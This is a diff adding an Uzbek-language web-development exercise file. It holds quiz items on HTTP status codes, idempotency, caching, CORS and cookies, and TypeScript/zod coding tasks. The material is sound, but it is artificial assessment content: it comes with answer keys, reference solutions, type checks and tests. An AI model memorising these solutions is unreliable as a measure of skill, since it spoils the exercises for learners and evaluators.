@@ -1,0 +1,3733 @@
+1-tom savol-mashqlari. Format izohi: specs2json.py ichidagi quiz() ustida.
+
+=== 1.1
+mode: quiz
+opts: 200 | 204 | 400 | 401 | 403 | 404 | 409 | 422
+--- intro
+Har holatda API qaysi status kodni qaytarishi kerak?
+--- pick
+Foydalanuvchi boshqa tashkilotning vazifasini o‘chirmoqchi.
+= 403 :: Foydalanuvchi ma’lum, lekin bu vazifaga huquqi yo‘q.
+= 404 :: Shunday ham bo‘ladi: begona vazifa borligining o‘zini yashirasiz.
+~ 401 :: `401` — “kimsan?” degani. Bu yerda foydalanuvchi ma’lum, unga ruxsat yo‘q.
+~ 400 :: So‘rovning shakli to‘g‘ri, muammo huquqda.
+~ 409 :: `409` — ikki o‘zgarish to‘qnashganda. Bu yerda to‘qnashuv yo‘q.
+--- pick
+Access token muddati tugagan.
+= 401 :: Frontend shu kodni ko‘rib tokenni yangilaydi va so‘rovni qaytaradi.
+~ 403 :: `403` — kimligi ma’lum, huquqi yo‘q. Muddati o‘tgan token esa kimligini isbotlamaydi.
+~ 400 :: So‘rovning o‘zi buzilmagan, faqat token eskirgan.
+--- pick
+`title` maydoni bo‘sh yuborilgan.
+= 400 :: Bo‘ladi. Muhimi — butun API bo‘yicha bitta kodni tanlash.
+= 422 :: JSON to‘g‘ri, lekin qiymat qoidaga mos emas. Butun API bo‘yicha bir xil ishlating.
+~ 409 :: `409` — joriy holat bilan ziddiyat. Bo‘sh sarlavha esa shunchaki noto‘g‘ri qiymat.
+~ 200 :: Xatoni `200` bilan qaytarsangiz, `response.ok` tekshiruvi uni sezmaydi.
+--- pick
+Ikki kishi bitta vazifani tahrirladi. Ikkinchisi yuborgan `version` eskirgan.
+= 409 :: Server joriy holat bilan ziddiyatni aytadi, mijoz yangi versiyani olib qayta uradi.
+~ 422 :: Qiymatlar to‘g‘ri. Muammo — ular eski holatga qarab yozilgan.
+~ 400 :: So‘rov shakli to‘g‘ri, faqat kechikkan.
+~ 403 :: Ikkalasining ham huquqi bor.
+--- pick
+Vazifa o‘chirildi, javobda tana yo‘q.
+= 204 :: Shuning uchun frontendda `response.json()` chaqirilmaydi — u bo‘sh tanada xato beradi.
+~ 200 :: Ishlaydi, lekin “tana yo‘q” ekanini aniq aytadigan kod bor.
+~ 404 :: `404` — topilmadi. Vazifa bor edi va o‘chirildi.
+
+=== 1.2
+mode: quiz
+--- intro
+Tarmoq uzildi, javob kelmadi. So‘rov serverga yetib borganmi-yo‘qmi, bilmaysiz.
+--- many
+Qaysi so‘rovlarni avtomatik qayta yuborish xavfsiz?
++ `GET /tasks` :: Faqat o‘qiydi.
++ `PUT /tasks/1` :: To‘liq holatni yozadi: ikkinchi marta ham natija o‘sha.
++ `DELETE /tasks/1` :: Ikkinchisi `404` olishi mumkin, lekin holat o‘zgarmaydi.
+- `POST /tasks` :: Birinchisi yetib borgan bo‘lsa, ikkinchi vazifa yaratiladi.
+- `PATCH /tasks/1` :: Amalga bog‘liq. “+1” kabi o‘zgarish ikki marta qo‘shiladi.
+--- pick
+“Idempotent” nimani anglatadi?
++ Bir marta yoki besh marta bajarilsa ham, serverdagi yakuniy holat bir xil :: Javob kodi farq qilishi mumkin, holat esa yo‘q.
+- Har safar bir xil javob qaytadi :: `DELETE` birinchi marta `204`, keyin `404` qaytarishi mumkin, u baribir idempotent.
+- Serverda hech narsani o‘zgartirmaydi :: Bu “safe” metod ta’rifi (`GET`, `HEAD`). `PUT` va `DELETE` o‘zgartiradi, lekin idempotent.
+--- pick
+`POST /tasks` ni ham xavfsiz qayta yuborish uchun nima kerak?
++ Mijoz `Idempotency-Key` yuboradi, server esa shu kalit bo‘yicha natijani eslab qoladi :: Qayta kelgan so‘rovga server yangi vazifa yaratmay, birinchi natijani qaytaradi (2-tom).
+- Qayta yuborishdan oldin 5 soniya kutish :: Kutish hech narsani hal qilmaydi: birinchi so‘rov allaqachon bajarilgan bo‘lishi mumkin.
+- `POST` o‘rniga `GET` ishlatish :: `GET` yozish uchun emas: uni brauzer, proksi va qidiruv robotlari o‘zi yuboraveradi.
+
+=== 1.3
+mode: quiz
+--- intro
+Nuxt ilovangizda uch xil javob bor. Har biriga `Cache-Control` qiymatini yozing.
+--- fill
+`/_nuxt/entry.B7x2k.js` — nomida hash bor, kontent o‘zgarsa nomi ham o‘zgaradi. :: public, …
+= public, max-age=31536000, immutable
+- /no-store|no-cache|private/i :: Bu fayl hech qachon o‘zgarmaydi: uni iloji boricha uzoq saqlash kerak.
+* /max-age=\d{7,}/i :: Saqlash muddatini qo‘ying: `max-age` bir yil atrofida (soniyalarda).
+* /immutable/i :: Yana bitta so‘z kerak: brauzerga “sahifa yangilansa ham qayta so‘rama” deydigan direktiva.
+! Bir yil = 31 536 000 soniya. Yangi versiya yangi nom bilan chiqadi, eski kesh hech kimga xalaqit bermaydi.
+--- fill
+`/` — bosh sahifa HTML’i, hammaga bir xil. Har deploy’da yangi JS fayllariga havola qiladi. :: no-…
+= no-cache
+- /immutable/i :: HTML o‘zgaradi: `immutable` bo‘lsa, foydalanuvchi eski sahifada qolib ketadi.
+- /private|no-store/i :: Sahifa hammaga bir xil, shaxsiy ma’lumot yo‘q. CDN’dan foydalansa bo‘ladi.
+- /(^|[^-\w])max-age=[1-9]\d{2,}/i :: Brauzerda uzoq saqlansa, deploy’dan keyin eski JS fayllarga havola qoladi va sahifa buziladi.
++ /no-cache|s-maxage=\d+|max-age=0/i :: Brauzer har safar tekshirsin (`no-cache` yoki `max-age=0`) yoki CDN qisqa saqlasin (`s-maxage`).
+! CDN’da qisqa saqlash ham yaxshi: `public, max-age=0, s-maxage=60, stale-while-revalidate=600`.
+--- fill
+`/api/me` — joriy foydalanuvchi. :: …
+= private, no-store
+- /public|s-maxage/i :: Shaxsiy javob umumiy keshga tushsa, uni boshqa odam oladi.
+* /no-store|private/i :: Bu javob faqat shu odamniki: umumiy keshga tushmasin.
+* /no-store/i :: `private` CDN’dan himoya qiladi, lekin brauzer diskida qoladi. Umuman saqlamaslik uchun direktiva bor.
+! `no-store` — hech qayerda, hatto brauzer diskida ham saqlanmasin.
+
+=== 1.4
+mode: quiz
+--- intro
+Konsolda shunday xato chiqdi:
+
+“Access to fetch at `https://api.app.uz/tasks` from origin `https://app.uz` has been blocked by CORS policy: The value of the `Access-Control-Allow-Origin` header in the response must not be the wildcard `*` when the request's credentials mode is `include`.”
+--- pick
+Nima bo‘lgan?
++ So‘rov cookie bilan ketgan, server esa `Access-Control-Allow-Origin: *` qaytargan :: Cookie bilan kelgan javobga brauzer `*` ni qabul qilmaydi: ruxsat aniq bitta saytga berilishi kerak.
+- Server so‘rovni rad etgan :: So‘rov yetib borgan va javob ham kelgan. Uni sahifaga bermagan — brauzer.
+- `https` va `http` aralashib ketgan :: Ikkala manzil ham `https`. Xatoda bu haqda gap yo‘q.
+- Foydalanuvchi tizimga kirmagan :: Unda `401` bo‘lardi. Bu — CORS header’i haqidagi xato.
+--- pick
+Qayerda tuzatiladi?
++ Serverda (API) :: CORS — serverning brauzerga bergan ruxsati. Frontend uni o‘ziga o‘zi bera olmaydi.
+- Frontendda: `mode: 'no-cors'` qo‘yiladi :: Xato yo‘qoladi, lekin javobni o‘qib bo‘lmaydi: u “opaque” bo‘lib qoladi.
+- Foydalanuvchining brauzer sozlamasida :: Himoyani o‘chirish yechim emas, buni har foydalanuvchidan so‘rab ham bo‘lmaydi.
+--- many
+API qaysi header’larni qaytarishi kerak?
++ `Access-Control-Allow-Origin: https://app.uz` :: Aniq origin.
++ `Access-Control-Allow-Credentials: true` :: Cookie bilan kelgan javobni o‘qishga ruxsat.
+- `Access-Control-Allow-Origin: *` :: Aynan shu qiymat xatoga sabab bo‘lgan.
+- `Access-Control-Allow-Origin: https://api.app.uz` :: Bu yerda so‘rov yuborgan sahifaning origin’i yoziladi, API’niki emas.
+! Yana bir yo‘l — Nuxt orqali proksi: brauzer faqat `app.uz` bilan gaplashadi va CORS umuman kerak bo‘lmaydi.
+
+=== 1.5
+mode: quiz
+opts: Yo‘q | Ha
+--- intro
+Sahifa `app.uz` da, API `api.app.uz` da. Qaysi so‘rovdan oldin brauzer `OPTIONS` (preflight) yuboradi?
+--- pick
+`GET /tasks`, maxsus header’siz.
+= Yo‘q :: Bu “oddiy” so‘rov: uni oddiy havola ham yubora olardi.
+~ Ha :: Oddiy `GET` ga ruxsat so‘ralmaydi. Brauzer uni yuboradi, javobni esa CORS header’iga qarab beradi.
+--- pick
+`POST /tasks`, `Content-Type: application/json`.
+= Ha :: `application/json` “oddiy” turlar ro‘yxatida yo‘q: eski HTML forma bunday so‘rov yubora olmagan.
+~ Yo‘q :: Oddiy turlar uchta: `text/plain`, `multipart/form-data`, `application/x-www-form-urlencoded`. JSON ular orasida yo‘q.
+--- pick
+`GET /tasks`, `Authorization: Bearer …` bilan.
+= Ha :: `Authorization` — maxsus header, metod `GET` bo‘lsa ham ruxsat so‘raladi.
+~ Yo‘q :: Metodga emas, header’ga qarang: `Authorization` maxsus hisoblanadi.
+--- pick
+`POST /upload`, `multipart/form-data` bilan fayl.
+= Yo‘q :: Bu turni HTML forma ham yuboradi, shuning uchun u “oddiy”.
+~ Ha :: `multipart/form-data` oddiy turlar ro‘yxatida bor. Maxsus header qo‘shsangizgina preflight ketadi.
+
+=== 1.6
+mode: quiz
+--- fill
+Sessiya cookie’si uchun header qiymatini yozing: nomi `__Host-session`, qiymati `abc123`; JS o‘qiy olmasin; faqat HTTPS; boshqa saytdan kelgan `POST` da yuborilmasin; 7 kun yashasin. :: __Host-session=abc123; …
+= __Host-session=abc123; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=604800
+- /domain\s*=/i :: `__Host-` prefiksi `Domain` ni taqiqlaydi: brauzer bunday cookie’ni saqlamaydi.
+- /samesite\s*=\s*none/i :: `None` — cookie’ni hamma joydan yuborishga ruxsat. Bizga teskarisi kerak.
+* /^(set-cookie:\s*)?__Host-session=\S+?(;|$)/ :: Boshi `__Host-session=abc123` bo‘lsin.
+* /;\s*httponly(\s*;|\s*$)/i :: JS o‘qiy olmasligi uchun atribut yetishmayapti.
+* /;\s*secure(\s*;|\s*$)/i :: Faqat HTTPS atributi yo‘q. `__Host-` ham uni talab qiladi.
+* /;\s*path=\/\s*(;|$)/i :: `__Host-` prefiksi `Path=/` ni majburiy qiladi.
+* /;\s*samesite=(lax|strict)/i :: Begona saytdan kelgan `POST` ni to‘xtatadigan atribut yo‘q.
+* /;\s*max-age=604800\b/i :: 7 kunni soniyada yozing: 7 × 24 × 60 × 60.
+! `Lax` begona saytdagi formadan yuborilgan `POST` ga cookie qo‘shmaydi, lekin oddiy havoladan o‘tganda qo‘shadi. `Strict` bo‘lsa, havoladan kelgan odam ham tizimga kirmagan ko‘rinadi.
+
+=== 1.7
+mode: quiz
+opts: `defer` yoki `type="module"` | `async` | `<head>` ichida kichik inline skript
+--- intro
+Uchta skript bor. Har birini qanday ulaysiz?
+--- pick
+Ilovaning asosiy bundle’i.
+= `defer` yoki `type="module"` :: HTML o‘qilishini to‘xtatmaydi va fayllar tartibi saqlanadi.
+~ `async` :: Qaysi fayl oldin yuklansa, o‘sha ishlaydi: tartib buziladi, DOM ham hali tayyor bo‘lmasligi mumkin.
+~ `<head>` ichida kichik inline skript :: Bundle katta, u sahifa chizilishini to‘xtatib qo‘yadi.
+--- pick
+Google Analytics.
+= `async` :: Mustaqil: hech kim uni kutmaydi, u ham hech kimni.
+~ `defer` yoki `type="module"` :: Ishlaydi, lekin statistika uchun navbatda turish shart emas.
+~ `<head>` ichida kichik inline skript :: Tashqi fayl sahifani bloklamasligi kerak.
+--- pick
+Qorong‘i yoki yorug‘ mavzuni qo‘yadigan 5 qatorlik skript. U sahifa chizilishidan oldin ishlashi shart.
+= `<head>` ichida kichik inline skript :: Bu yerda bloklash — aynan kerakli xususiyat: sahifa birinchi marta to‘g‘ri rangda chiziladi.
+~ `defer` yoki `type="module"` :: Skript HTML o‘qib bo‘lingach ishlaydi: foydalanuvchi bir lahza noto‘g‘ri rangni ko‘radi.
+~ `async` :: Qachon ishlashi noma’lum: ko‘pincha kech qoladi va sahifa miltillaydi.
+
+=== 1.9
+mode: quiz
+--- intro
+Vazifalar sahifasining LCP’si mobil qurilmada 4,8 s. Lighthouse aytadi: LCP elementi — banner rasmi (1,2 MB PNG); sahifa SPA rejimida; shrift `font-display` siz yuklanadi.
+--- order
+Choralarni foydasi kattasidan boshlab tartiblang.
+1. Rasm: AVIF/WebP, to‘g‘ri o‘lcham (`srcset`), `fetchpriority="high"` :: LCP elementi shu: 1,2 MB o‘rniga 100 KB atrofida bo‘ladi.
+2. Sahifani SSR yoki SSG qilish :: HTML bilan birga LCP elementi ham keladi, JS kutilmaydi.
+3. Shrift: `font-display: swap` va `preload` :: Matn tezroq ko‘rinadi, lekin bu yerda LCP — rasm.
+4. Qayta o‘lchash :: Yutuqni taxmin emas, o‘lchov ko‘rsatadi.
+--- pick
+Banner rasmiga `loading="lazy"` qo‘yish LCP’ga qanday ta’sir qiladi?
++ Yomonlashtiradi :: Brauzer rasmni yuklashni keyinga suradi. Birinchi ekrandagi rasm teskarisiga ustuvor bo‘lishi kerak.
+- Yaxshilaydi: rasm keyin yuklanadi :: LCP aynan shu rasm chizilgan vaqtni o‘lchaydi. Keyinga surilsa, LCP ham kechikadi.
+- Ta’sir qilmaydi :: LCP elementi shu rasm, uning yuklanish vaqti to‘g‘ridan-to‘g‘ri natijaga kiradi.
+
+=== 1.10
+mode: quiz
+opts: `200 (from disk cache)` | `304 Not Modified` | Oddiy `200`
+--- intro
+Network panelida uch xil natija ko‘rinadi. Har gap qaysi biri haqida?
+--- pick
+So‘rov tarmoqqa umuman chiqmagan.
+= `200 (from disk cache)` :: `max-age` hali tugamagan, brauzer serverdan so‘ramaydi.
+~ `304 Not Modified` :: Bu javobni server bergan, demak so‘rov tarmoqqa chiqqan.
+~ Oddiy `200` :: Bu — to‘liq yuklab olish.
+--- pick
+Brauzer serverdan “o‘zgardimi?” deb so‘ragan, javobda fayl yo‘q.
+= `304 Not Modified` :: Brauzer `If-None-Match` yoki `If-Modified-Since` yuboradi, server tanasiz javob beradi.
+~ `200 (from disk cache)` :: Bu holda server umuman bezovta qilinmaydi.
+~ Oddiy `200` :: Unda fayl to‘liq keladi.
+--- pick
+Eng tezi.
+= `200 (from disk cache)` :: Tarmoq aylanishi ham yo‘q.
+~ `304 Not Modified` :: Fayl yuklanmaydi, lekin serverga borib kelish bor: sekin tarmoqda bu 100–300 ms.
+~ Oddiy `200` :: Eng sekini shu: borib kelish ham, yuklab olish ham bor.
+
+=== 1.11
+mode: quiz
+--- intro
+Jamoadoshingiz taklif qildi: “`Access-Control-Allow-Origin` ga so‘rovdagi `Origin` qiymatini qaytaramiz va `Allow-Credentials: true` qo‘yamiz. Shunda hamma frontendlarimiz ishlaydi.”
+--- pick
+Bu nimaga olib keladi?
++ Istalgan sayt foydalanuvchining cookie’si bilan API’dan ma’lumot o‘qiy oladi :: `evil.com` ham o‘z `Origin` ini yuboradi va ruxsat oladi. Himoya umuman qolmaydi.
+- Brauzer bunday javobni rad etadi :: `*` bilan rad etardi. Aniq origin qaytganda esa hammasi “to‘g‘ri” ko‘rinadi, xavfi ham shunda.
+- Faqat o‘zimizning saytlar ishlaydi :: Server hech kimni tekshirmayapti: kim so‘rasa, o‘shaga ruxsat beradi.
+--- line
+To‘g‘ri yechimdagi asosiy qatorni toping: begona origin aynan qayerda to‘xtaydi?
+```js
+const ALLOWED = new Set(['https://app.uz', 'https://admin.app.uz'])
+function cors(req, res) {
+  const origin = req.headers.origin
+  if (!ALLOWED.has(origin)) return
+  res.setHeader('Access-Control-Allow-Origin', origin)
+  res.setHeader('Access-Control-Allow-Credentials', 'true')
+  res.setHeader('Vary', 'Origin')
+}
+```
++ 4 :: Ro‘yxatda yo‘q origin hech qanday header olmaydi, brauzer esa javobni sahifaga bermaydi.
+- 5 :: Bu qator ruxsat beradi. To‘xtatadigan qator undan oldin turibdi.
+- 1 :: Ro‘yxatning o‘zi hech narsani to‘xtatmaydi, uni tekshirish kerak.
+--- pick
+7-qatordagi `Vary: Origin` nega kerak?
++ CDN bir saytga berilgan ruxsatni boshqasiga bermasligi uchun :: Javob `Origin` ga bog‘liq. CDN har origin uchun alohida nusxa saqlaydi.
+- Brauzer usiz CORS’ni umuman qabul qilmaydi :: Qabul qiladi. Muammo keshda: bir origin uchun berilgan javob boshqasiga ketib qoladi.
+- Bu ortiqcha qator :: CDN yoki proksi bo‘lsa, usiz ba’zi saytlarda kutilmagan CORS xatolari chiqadi.
+
+=== 3.1
+mode: code
+lang: ts
+--- note
+Avval kompilyator <code>b</code> haqida nima deyotganini o‘qing. Keyin <code>b</code> ni toraytirish (narrowing) bilan tuzating: <code>title</code> satr bo‘lsa — katta harflarda, aks holda bo‘sh satr qaytsin.
+--- starter
+function a(x: any) { return x.title.toUpperCase() }
+function b(x: unknown) { return x.title.toUpperCase() }
+
+console.log(a({ title: 'deploy' }))
+// Izohni oching: kompilyator jim turadi, kod esa ishlaganda yiqiladi
+// console.log(a({ name: 'deploy' }))
+--- solution
+function a(x: any) { return x.title.toUpperCase() }
+function b(x: unknown) {
+  if (typeof x === 'object' && x !== null && 'title' in x && typeof x.title === 'string') {
+    return x.title.toUpperCase()
+  }
+  return ''
+}
+
+console.log(a({ title: 'deploy' }), b({ title: 'deploy' }), b(42))
+--- types
+//# b har qanday qiymatni qabul qiladi
+b(42); b(null); b({ title: 'x' }); b({ name: 'x' })
+//# b ning natijasi — aniq string (any emas) :: Natija tipi `any` yoki boshqa narsa bo‘lib qolgan. `any` parametr ishlatmadingizmi?
+type _ = Expect<Equal<ReturnType<typeof b>, string>>
+//# a haqida kompilyator hech narsa demaydi — any shunday ishlaydi
+type _ = Expect<Equal<ReturnType<typeof a>, any>>
+--- tests
+test('title bor: katta harflarda', () => expect(b({ title: 'deploy' })).toBe('DEPLOY'))
+test('title yo‘q, son yoki null: yiqilmaydi, bo‘sh satr', () => { for (const v of [{ name: 'x' }, 42, null, undefined, { title: 7 }]) expect(b(v)).toBe('') })
+
+=== 3.2
+mode: code
+lang: ts
+--- note
+Uchta tipni <code>Omit</code>, <code>Pick</code> va <code>Record</code> bilan yozing. Maydonlarni qo‘lda takrorlamang: <code>Task</code> o‘zgarsa, ular ham o‘zi o‘zgarsin.
+--- dts
+type Task = {
+  id: string
+  title: string
+  description: string | null
+  status: 'todo' | 'in_progress' | 'done'
+  priority: 1 | 2 | 3
+  createdAt: string
+  version: number
+}
+--- starter
+// 1) Yaratish uchun kirish: id, createdAt va version’ni server qo‘yadi
+type CreateTask = Task
+
+// 2) Statusni almashtirish: faqat status va version
+type ChangeStatus = Task
+
+// 3) Doska: har status uchun vazifalar ro‘yxati
+type Board = Task
+
+// Tekshirib ko‘ring: kursorni nomga qo‘ying
+declare const board: Board
+const first = board
+--- solution
+type CreateTask = Omit<Task, 'id' | 'createdAt' | 'version'>
+type ChangeStatus = Pick<Task, 'status' | 'version'>
+type Board = Record<Task['status'], Task[]>
+
+declare const board: Board
+const first = board
+--- types
+//# CreateTask: id, createdAt, version yo‘q :: Kalitlar mos emas: `title`, `description`, `status`, `priority` qolishi kerak.
+type _ = Expect<Equal<keyof CreateTask, 'title' | 'description' | 'status' | 'priority'>>
+//# CreateTask maydonlari o‘z tipini saqlagan
+type _ = Expect<Equal<CreateTask['priority'], 1 | 2 | 3>>
+type _2 = Expect<Equal<CreateTask['description'], string | null>>
+//# ChangeStatus: faqat status va version :: Kalitlar mos emas.
+type _ = Expect<Equal<keyof ChangeStatus, 'status' | 'version'>>
+type _2 = Expect<Equal<ChangeStatus['version'], number>>
+//# Board: uchala status uchun Task[] :: Har status kaliti ostida `Task[]` bo‘lishi kerak.
+type _ = Expect<Equal<Board[Task['status']], Task[]>>
+type _2 = Expect<Equal<keyof Board, Task['status']>>
+//# Board’da yo‘q status — xato
+// @ts-expect-error
+declare const b: Board; b.archived
+
+=== 3.5
+mode: code
+lang: ts
+--- note
+Kursorni <code>config.retries</code> va <code>strict.retries</code> ustiga qo‘ying: tip pastdagi panelda chiqadi. Keyin uchala <code>unknown</code> o‘rniga ko‘rgan tipingizni qo‘lda yozing (<code>typeof</code> siz).
+--- starter
+type Config = { baseURL: string; retries: number | 'off' }
+
+const config = { baseURL: '/api', retries: 3 } as const satisfies Config
+const strict: Config = { baseURL: '/api', retries: 3 }
+
+config.retries
+strict.retries
+
+type A = unknown   // config.retries
+type B = unknown   // config.baseURL
+type C = unknown   // strict.retries
+--- solution
+type Config = { baseURL: string; retries: number | 'off' }
+
+const config = { baseURL: '/api', retries: 3 } as const satisfies Config
+const strict: Config = { baseURL: '/api', retries: 3 }
+
+config.retries
+strict.retries
+
+type A = 3
+type B = '/api'
+type C = number | 'off'
+--- types
+//# A = config.retries :: `as const` qiymatni literalga aylantiradi, `satisfies` esa uni kengaytirmaydi.
+type _ = Expect<Equal<A, typeof config.retries>>
+//# B = config.baseURL :: `string` emas: `as const` tufayli aniq satr.
+type _ = Expect<Equal<B, typeof config.baseURL>>
+//# C = strict.retries :: `: Config` yozilsa, qiymat emas, e’lon qilingan tip ko‘rinadi.
+type _ = Expect<Equal<C, number | 'off'>>
+//# config.retries ustida toFixed() — ruxsat, chunki u aniq son
+config.retries.toFixed(1)
+//# strict.retries ustida toFixed() — xato: 'off' bo‘lishi ham mumkin
+// @ts-expect-error
+strict.retries.toFixed(1)
+
+=== 3.7
+mode: code
+lang: ts
+--- note
+Query’dan hamma narsa satr bo‘lib keladi. Sxema yozing: <code>status</code> — ixtiyoriy, uch qiymatdan biri; <code>page</code> — songa aylansin, butun, kamida 1, bo‘lmasa 1; <code>q</code> — ixtiyoriy, chetdagi bo‘shliqlari olib tashlangan, ko‘pi bilan 100 belgi.
+--- starter
+import { z } from 'zod'
+
+const FilterSchema = z.object({
+  // status, page, q
+})
+type Filters = z.infer<typeof FilterSchema>
+
+console.log(FilterSchema.safeParse({ status: 'done', page: '3', q: '  hisobot ' }))
+--- solution
+import { z } from 'zod'
+
+const FilterSchema = z.object({
+  status: z.enum(['todo', 'in_progress', 'done']).optional(),
+  page: z.coerce.number().int().min(1).default(1),
+  q: z.string().trim().max(100).optional(),
+})
+type Filters = z.infer<typeof FilterSchema>
+
+console.log(FilterSchema.safeParse({ status: 'done', page: '3', q: '  hisobot ' }))
+--- types
+//# Filters.page — number (undefined emas) :: `page` doim son bo‘lishi kerak: `default` bo‘lsa, `undefined` qolmaydi.
+type _ = Expect<Equal<Filters['page'], number>>
+//# Filters.status — uch qiymat yoki undefined
+type _ = Expect<Equal<Filters['status'], 'todo' | 'in_progress' | 'done' | undefined>>
+//# Filters.q — string yoki undefined
+type _ = Expect<Equal<Filters['q'], string | undefined>>
+--- tests
+const ok = v => { const r = FilterSchema.safeParse(v); if (!r.success) throw new Error('o‘tishi kerak edi: ' + r.error.issues[0].message); return r.data }
+const no = v => expect(FilterSchema.safeParse(v).success).toBe(false)
+test('bo‘sh query: page = 1', () => expect(ok({}).page).toBe(1))
+test('page satrdan songa aylanadi', () => expect(ok({ page: '3' }).page).toBe(3))
+test('page = 0, 1.5 yoki abc — xato', () => { no({ page: '0' }); no({ page: '1.5' }); no({ page: 'abc' }) })
+test('q chetidagi bo‘shliqlar olib tashlanadi', () => expect(ok({ q: '  hisobot ' }).q).toBe('hisobot'))
+test('q 100 belgidan uzun bo‘lsa — xato', () => no({ q: 'a'.repeat(101) }))
+test('noma’lum status — xato', () => no({ status: 'archived' }))
+
+=== 3.8
+mode: code
+lang: ts
+--- note
+<code>FormState&lt;T&gt;</code> ni mapped type bilan yozing: <code>T</code> ning har maydoni uchun <code>{ value, touched, error? }</code>.
+--- dts
+type CreateTask = {
+  title: string
+  priority: 1 | 2 | 3
+  dueDate: string | null
+}
+--- starter
+type FormState<T> = {
+  // T ning har kaliti uchun: { value: …; touched: boolean; error?: string }
+}
+
+type S = FormState<CreateTask>
+--- solution
+type FormState<T> = {
+  [K in keyof T]: { value: T[K]; touched: boolean; error?: string }
+}
+
+type S = FormState<CreateTask>
+--- types
+//# Kalitlar T niki bilan bir xil :: Kalitlarni qo‘lda yozmang: `[K in keyof T]`.
+type _ = Expect<Equal<keyof FormState<CreateTask>, 'title' | 'priority' | 'dueDate'>>
+//# title.value — string
+type _ = Expect<Equal<FormState<CreateTask>['title']['value'], string>>
+//# priority.value — 1 | 2 | 3 (number emas) :: `T[K]` aniq tipni saqlaydi.
+type _ = Expect<Equal<FormState<CreateTask>['priority']['value'], 1 | 2 | 3>>
+//# touched — majburiy, error — ixtiyoriy
+type F = FormState<{ a: number }>['a']
+const x: F = { value: 1, touched: false }
+// @ts-expect-error
+const y: F = { value: 1 }
+//# Boshqa obyekt uchun ham ishlaydi
+type _ = Expect<Equal<FormState<{ n: Date }>['n']['value'], Date>>
+
+=== 3.9
+mode: code
+lang: ts
+--- note
+Hozir <code>as Filters</code> kompilyatorni aldayapti: natija filtrga o‘xshamaydi, lekin xato yo‘q. <code>loadFilters</code> ni sxema bilan tekshiradigan qiling. Buzilgan JSON yoki noto‘g‘ri shaklda <code>{}</code> qaytsin.
+--- starter
+import { z } from 'zod'
+
+const FilterSchema = z.object({
+  status: z.enum(['todo', 'in_progress', 'done']).optional(),
+  q: z.string().max(100).optional(),
+})
+type Filters = z.infer<typeof FilterSchema>
+
+function loadFilters(raw: string | null): Filters {
+  return JSON.parse(raw ?? '{}') as Filters
+}
+
+// Kompilyator jim. Natijaga qarang:
+console.log(loadFilters('{"status":"hammasi","q":42}'))
+--- solution
+import { z } from 'zod'
+
+const FilterSchema = z.object({
+  status: z.enum(['todo', 'in_progress', 'done']).optional(),
+  q: z.string().max(100).optional(),
+})
+type Filters = z.infer<typeof FilterSchema>
+
+function loadFilters(raw: string | null): Filters {
+  try {
+    const r = FilterSchema.safeParse(JSON.parse(raw ?? '{}'))
+    return r.success ? r.data : {}
+  } catch {
+    return {}
+  }
+}
+
+console.log(loadFilters('{"status":"hammasi","q":42}'))
+--- types
+//# loadFilters: string | null → Filters
+type _ = Expect<Equal<Parameters<typeof loadFilters>, [raw: string | null]>>
+type _2 = Expect<Equal<ReturnType<typeof loadFilters>, Filters>>
+--- tests
+test('to‘g‘ri qiymat o‘zgarmay o‘tadi', () => expect(loadFilters('{"status":"done","q":"hisobot"}')).toEqual({ status: 'done', q: 'hisobot' }))
+test('eski versiya yozgan qiymat — {}', () => expect(loadFilters('{"status":"hammasi","q":42}')).toEqual({}))
+test('buzilgan JSON — {}', () => expect(loadFilters('{status:')).toEqual({}))
+test('null (hali saqlanmagan) — {}', () => expect(loadFilters(null)).toEqual({}))
+test('begona maydon tashlab yuboriladi', () => expect(loadFilters('{"status":"todo","admin":true}')).toEqual({ status: 'todo' }))
+
+=== 3.10
+mode: quiz
+opts: Faqat `type` | Faqat `interface` | Ikkalasi ham
+--- intro
+Har birini nima bilan yozish mumkin?
+--- pick
+`Task` — oddiy obyekt shakli.
+= Ikkalasi ham :: Obyekt shakli uchun farq deyarli yo‘q. Loyihada bittasini tanlab, izchil yozing.
+~ Faqat `type` :: `interface Task { … }` ham ishlaydi.
+~ Faqat `interface` :: `type Task = { … }` ham ishlaydi.
+--- pick
+`'todo' | 'done'`
+= Faqat `type` :: `interface` union bo‘la olmaydi: u faqat obyekt shaklini tasvirlaydi.
+~ Ikkalasi ham :: `interface` faqat obyekt shaklini tasvirlaydi, unionni esa yo‘q.
+~ Faqat `interface` :: Aksincha.
+--- pick
+`[number, number]`
+= Faqat `type` :: Tuple ham, primitiv ham, union ham — `type`.
+~ Ikkalasi ham :: Tuple’ga nom berish uchun `type` kerak.
+~ Faqat `interface` :: Aksincha.
+--- pick
+Global `Window` ga `__APP_VERSION__` maydonini qo‘shish.
+= Faqat `interface` :: Bir xil nomli `interface` lar qo‘shilib ketadi (declaration merging): `declare global { interface Window { … } }`.
+~ Faqat `type` :: Bir xil nomli ikkita `type` — “Duplicate identifier” xatosi.
+~ Ikkalasi ham :: `type` qo‘shilib ketmaydi, takror e’lon qilinsa xato beradi.
+
+=== 3.11
+mode: code
+lang: ts
+--- note
+1) <code>LoadResult</code> ni <code>typeof useTasks</code> dan chiqaring: <code>load</code> tugaganda qanday qiymat beradi? 2) Xuddi shuni istalgan composable uchun qiladigan <code>LoadOf&lt;F&gt;</code> ni <code>infer</code> bilan yozing.
+--- dts
+type Task = { id: string; title: string }
+declare function useTasks(): {
+  tasks: Task[]
+  load: (projectId: string) => Promise<{ items: Task[]; nextCursor: string | null }>
+}
+declare function useUsers(): { load: () => Promise<string[]> }
+--- starter
+// 1) useTasks → qaytargan obyekt → load → Promise → ichidagi tip
+type LoadResult = typeof useTasks
+
+// 2) har qanday composable uchun
+type LoadOf<F> = F
+--- solution
+type LoadResult = Awaited<ReturnType<ReturnType<typeof useTasks>['load']>>
+
+type LoadOf<F> = F extends (...args: any[]) => { load: (...args: any[]) => Promise<infer R> } ? R : never
+--- types
+//# LoadResult = { items: Task[]; nextCursor: string | null } :: Zanjir: `ReturnType` → `['load']` → `ReturnType` → `Awaited`.
+type _ = Expect<Equal<LoadResult, { items: Task[]; nextCursor: string | null }>>
+//# LoadOf<typeof useTasks> — xuddi shu tip :: `F extends (...args: any[]) => { load: (...args: any[]) => Promise<infer R> } ? … : …`
+type _ = Expect<Equal<LoadOf<typeof useTasks>, { items: Task[]; nextCursor: string | null }>>
+//# LoadOf<typeof useUsers> = string[]
+type _ = Expect<Equal<LoadOf<typeof useUsers>, string[]>>
+//# load bo‘lmasa — never
+type _ = Expect<Equal<LoadOf<() => { save: () => void }>, never>>
+
+=== 3.12
+mode: quiz
+--- intro
